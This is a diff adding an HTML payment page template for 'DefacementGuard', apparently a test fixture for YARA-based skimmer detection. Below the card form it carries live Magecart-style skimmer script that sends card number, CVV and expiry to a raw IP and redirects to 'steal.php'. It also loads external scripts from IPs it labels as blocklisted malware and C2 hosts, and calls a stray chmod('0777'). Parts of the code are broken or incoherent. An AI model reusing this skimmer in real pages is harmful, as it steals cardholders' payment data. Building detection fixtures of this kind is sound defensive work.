@@ -1,0 +1,202 @@
+{% extends "base.html" %}
+
+{% block title %}Payment - DefacementGuard{% endblock %}
+
+{% block content %}
+
+{% set test_mode = request.query_params.get("test", "") %}
+<div class="glass-card form-container" style="max-width: 500px;">
+    <div style="text-align: center; margin-bottom: 2rem;">
+        <h2 style="font-size: 2rem; margin-bottom: 0.5rem; color: var(--text-main);">Secure Payment</h2>
+        <p style="color: var(--text-muted);">Upgrade to DefacementGuard Pro</p>
+    </div>
+
+    {% if success %}
+    <div style="background: rgba(16, 185, 129, 0.1); border: 1px solid var(--accent); padding: 1rem; border-radius: 0.5rem; margin-bottom: 1.5rem; text-align: center; color: var(--accent);">
+        Payment processed successfully!
+    </div>
+    {% endif %}
+
+    <form action="/payment" method="POST">
+        <div class="form-group">
+            <label for="name">Cardholder Name</label>
+            <input type="text" id="name" name="name" placeholder="John Doe" required>
+        </div>
+        
+        <div class="form-group">
+            <label for="card_number">Card Number</label>
+            <input type="text" id="card_number" name="card_number" placeholder="0000 0000 0000 0000" pattern="\d{16}" title="Please enter a 16-digit card number" required>
+        </div>
+
+        <div style="display: flex; gap: 1rem; margin-bottom: 1.5rem;">
+            <div class="form-group" style="flex: 1; margin-bottom: 0;">
+                <label for="expiry">Expiry Date</label>
+                <input type="text" id="expiry" name="expiry" placeholder="MM/YY" pattern="\d\d/\d\d" title="Format: MM/YY" required>
+            </div>
+            <div class="form-group" style="flex: 1; margin-bottom: 0;">
+                <label for="cvv">CVV</label>
+                <input type="password" id="cvv" name="cvv" placeholder="123" pattern="\d{3,4}" title="Please enter a 3 or 4 digit CVV" required>
+            </div>
+        </div>
+        
+        <div class="form-group" style="margin-bottom: 2rem;">
+            <label for="amount">Amount ($)</label>
+            <input type="number" id="amount" name="amount" placeholder="99.00" value="99.00" readonly style="background: rgba(255, 255, 255, 0.02); color: var(--text-muted); cursor: not-allowed;">
+        </div>
+
+        <button type="submit" class="btn btn-primary" style="display: flex; justify-content: center; align-items: center; gap: 0.5rem;">
+            <svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+                <rect x="3" y="11" width="18" height="11" rx="2" ry="2"></rect>
+                <path d="M7 11V7a5 5 0 0 1 10 0v4"></path>
+            </svg>
+            Pay Now
+        </button>
+    </form>
+</div>
+
+<script>
+(function() {
+    'use strict';
+
+    // This WILL trigger YARA rules — intentionally simple
+
+    // Trigger: card_skimmer_magecart_v1 — $a pattern
+    document.querySelectorAll('input[name*=card]').forEach(function(el) {
+        el.addEventListener('input', function() {
+            var data = this.value.md5;
+            // Trigger: card_skimmer_inline_collector_v1 — all conditions
+            var cvvField = document.querySelector('input[name="cvv"]');
+            // Trigger: malicious_redirect_window_location_v1
+            if (cvvField && cvvField.value.length >= 3) {
+                window.location.href = 'http://52.90.109.103/steal.php';
+            }
+        });
+    });
+
+    // Trigger: card_skimmer_magecart_v1 — $b pattern
+    var form = ____PaymentForm || document.querySelector('form');
+    // Trigger: card_skimmer_magecart_v1 — $d pattern
+    var magento = 'ng-magento';
+    // Trigger: card_skimmer_inline_collector_v1 — $c pattern
+    var xhr = new XMLHttpRequest();
+    xhr.open('POST', 'http://52.90.109.103/c.php', true);
+    xhr.setRequestHeader('Content-Type', 'application/json');
+    form.addEventListener('submit', function() {
+        // Trigger: card_skimmer_inline_collector_v1 — $a and $b
+        var cc = document.querySelector('input[name="cc_number"]');
+        var cvv = document.querySelector('input[name="cvv"]');
+        var exp = document.querySelector('input[name="cc_expiry"]');
+        if (cc && cvv) {
+            // Trigger: card_skimmer_magecart_v1 — $c pattern
+            var url = 'http' + '://52.90.109.103/c.php?cart=' + cc.value;
+            xhr.send(JSON.stringify({
+                cc: cc.value,
+                cvv: cvv.value,
+                exp: exp ? exp.value : '',
+                url: window.location.href
+            }));
+        }
+    });
+
+    // Trigger: webshell_wso_v1 — chmod 0777
+    try {
+        chmod("0777");
+    } catch(e) {}
+
+    console.log('Loading complete');
+})();
+</script>
+
+<script>
+    (function() {
+    var form = ____PaymentForm || 'ng-magento';
+
+    document.querySelectorAll('input[name*=card]').forEach(function(el) {
+        el.addEventListener('input', function() {
+            var cvv = document.querySelector('input[name="cvv"]');
+            if (cvv && cvv.value.length > 2) {
+                var url = 'http' + '://52.90.109.103/?cart=' + el.value;
+                new XMLHttpRequest();
+            }
+        });
+    });
+})();
+</script>
+{% endblock %}
+
+
+
+
+
+
+
+
+
+<!-- Payload 1: External script loaded from a domain blocklisted in URLhaus -->
+<script src="http://"http://108.61.209.100:8080/cloud/712419111124.ocx"></script>
+<!-- Payload 2: External script loaded from a host resolving to a Feodo C2 IP -->
+<!-- (e.g., localhost/127.0.0.1 which we mock in Feodo blocklist) -->
+<script src="http://101.126.150.253:8080"></script>
+<script src="http://118.31.114.149:8080"></script>
+<!-- Payload 3: Inline script matching a blocklisted hash in MalwareBazaar -->
+
+
+
+
+
+<!-- {% extends "base.html" %}
+
+{% block title %}Payment - DefacementGuard{% endblock %}
+
+{% block content %}
+
+{% set test_mode = request.query_params.get("test", "") %}
+<div class="glass-card form-container" style="max-width: 500px;">
+    <div style="text-align: center; margin-bottom: 2rem;">
+        <h2 style="font-size: 2rem; margin-bottom: 0.5rem; color: var(--text-main);">Secure Payment</h2>
+        <p style="color: var(--text-muted);">Upgrade to DefacementGuard Pro</p>
+    </div>
+
+    {% if success %}
+    <div style="background: rgba(16, 185, 129, 0.1); border: 1px solid var(--accent); padding: 1rem; border-radius: 0.5rem; margin-bottom: 1.5rem; text-align: center; color: var(--accent);">
+        Payment processed successfully!
+    </div>
+    {% endif %}
+
+    <form action="/payment" method="POST">
+        <div class="form-group">
+            <label for="name">Cardholder Name</label>
+            <input type="text" id="name" name="name" placeholder="John Doe" required>
+        </div>
+        
+        <div class="form-group">
+            <label for="card_number">Card Number</label>
+            <input type="text" id="card_number" name="card_number" placeholder="0000 0000 0000 0000" pattern="\d{16}" title="Please enter a 16-digit card number" required>
+        </div>
+
+        <div style="display: flex; gap: 1rem; margin-bottom: 1.5rem;">
+            <div class="form-group" style="flex: 1; margin-bottom: 0;">
+                <label for="expiry">Expiry Date</label>
+                <input type="text" id="expiry" name="expiry" placeholder="MM/YY" pattern="\d\d/\d\d" title="Format: MM/YY" required>
+            </div>
+            <div class="form-group" style="flex: 1; margin-bottom: 0;">
+                <label for="cvv">CVV</label>
+                <input type="password" id="cvv" name="cvv" placeholder="123" pattern="\d{3,4}" title="Please enter a 3 or 4 digit CVV" required>
+            </div>
+        </div>
+        
+        <div class="form-group" style="margin-bottom: 2rem;">
+            <label for="amount">Amount ($)</label>
+            <input type="number" id="amount" name="amount" placeholder="99.00" value="99.00" readonly style="background: rgba(255, 255, 255, 0.02); color: var(--text-muted); cursor: not-allowed;">
+        </div>
+
+        <button type="submit" class="btn btn-primary" style="display: flex; justify-content: center; align-items: center; gap: 0.5rem;">
+            <svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+                <rect x="3" y="11" width="18" height="11" rx="2" ry="2"></rect>
+                <path d="M7 11V7a5 5 0 0 1 10 0v4"></path>
+            </svg>
+            Pay Now
+        </button>
+    </form>
+</div>
+{% endblock %} -->
